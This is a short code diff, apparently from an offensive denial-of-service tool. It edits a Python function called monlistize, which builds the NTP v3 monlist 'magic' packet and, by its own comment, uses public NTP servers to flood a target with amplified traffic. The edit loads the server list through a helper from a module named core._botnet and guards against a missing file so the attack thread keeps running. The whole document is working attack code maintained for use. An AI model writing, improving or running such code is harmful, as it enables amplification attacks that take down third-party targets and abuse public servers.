@@ -28,9 +28,10 @@ data = "\x1b\x00\x00\x00"+"\x00"*11*4 # NTP v3 Monlist 'magic' packet!
 def monlistize(ip, rounds):
     n=0
     try: # (NTP) Amplification attack uses publically accessible NTP servers to flood a target with NTP response traffic
-        with open(ntp_file) as f: # extract NTP servers from file
-            ntp_d = f.read().splitlines()
-        f.close()
+        from core._botnet import roster_for
+        ntp_d, _usable = roster_for("MONLIST", ntp_file, kind="ntp")
+        if not _usable: # a missing file used to crash the thread
+            return
         p_num=0
         for x in range (0,int(rounds)):
             try:
